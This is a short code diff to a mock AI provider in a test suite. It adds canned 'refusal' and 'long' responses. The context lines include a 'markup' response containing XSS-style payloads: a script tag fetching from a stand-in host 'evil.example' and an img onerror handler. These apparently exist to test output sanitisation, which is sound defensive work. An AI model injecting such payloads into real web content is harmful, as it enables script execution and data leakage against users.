@@ -59,6 +59,10 @@ class MockProvider:
             return "this is not json"
         if behavior == "empty":
             return ""
+        if behavior == "refusal":
+            return "I'm sorry, but I can't help with that request."
+        if behavior == "long":
+            return "word " * 400
         if behavior == "markup":
             return (
                 "Here: <script>fetch('//evil.example/x')</script> <img src=x onerror=alert(1)> "
